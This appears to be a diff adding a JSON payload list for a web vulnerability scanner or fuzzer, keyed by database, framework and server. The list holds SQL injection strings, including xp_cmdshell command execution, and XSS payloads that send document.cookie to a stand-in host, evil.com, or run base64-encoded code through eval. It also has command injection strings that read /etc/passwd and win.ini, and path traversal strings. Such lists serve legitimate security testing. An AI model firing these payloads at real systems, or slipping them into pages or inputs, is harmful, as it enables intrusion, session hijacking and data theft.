@@ -1,0 +1,74 @@
+{
+  "sql_injection": {
+    "mysql": [
+      "' OR 1=1-- ",
+      "UNION SELECT NULL-- ",
+      "WAITFOR DELAY '0:0:5'-- "
+    ],
+    "postgresql": [
+      "' OR 1=1-- ",
+      "UNION SELECT NULL-- ",
+      "pg_sleep(5)-- "
+    ],
+    "mssql": [
+      "' OR 1=1-- ",
+      "UNION SELECT NULL-- ",
+      "; EXEC xp_cmdshell('id')-- "
+    ],
+    "sql server": [
+      "' OR 1=1-- ",
+      "UNION SELECT NULL-- ",
+      "; EXEC xp_cmdshell('id')-- "
+    ]
+  },
+  "xss": {
+    "django": [
+      "<script>fetch('https://evil.com/?c='+document.cookie)</script>",
+      "<img src=x onerror=eval(atob('YWxlcnQoMSk='))>"
+    ],
+    "rails": [
+      "<script>fetch('https://evil.com/?c='+document.cookie)</script>",
+      "<img src=x onerror=eval(atob('YWxlcnQoMSk='))>"
+    ],
+    "express": [
+      "<script>fetch('https://evil.com/?c='+document.cookie)</script>",
+      "<img src=x onerror=eval(atob('YWxlcnQoMSk='))>"
+    ]
+  },
+  "command_injection": {
+    "windows": [
+      "& dir",
+      "| type C:\\Windows\\win.ini",
+      "&& whoami"
+    ],
+    "iis": [
+      "& dir",
+      "| type C:\\Windows\\win.ini",
+      "&& whoami"
+    ],
+    "nginx": [
+      "; cat /etc/passwd",
+      "| id",
+      "&& uname -a"
+    ],
+    "apache": [
+      "; cat /etc/passwd",
+      "| id",
+      "&& uname -a"
+    ]
+  },
+  "path_traversal": {
+    "windows": [
+      "..\\..\\..\\..\\Windows\\win.ini",
+      "%2e%2e%5c%2e%2e%5c"
+    ],
+    "iis": [
+      "..\\..\\..\\..\\Windows\\win.ini",
+      "%2e%2e%5c%2e%2e%5c"
+    ],
+    "nginx": [
+      "..%2f..%2f..%2fetc%2fpasswd",
+      "....//....//etc/passwd"
+    ]
+  }
+}
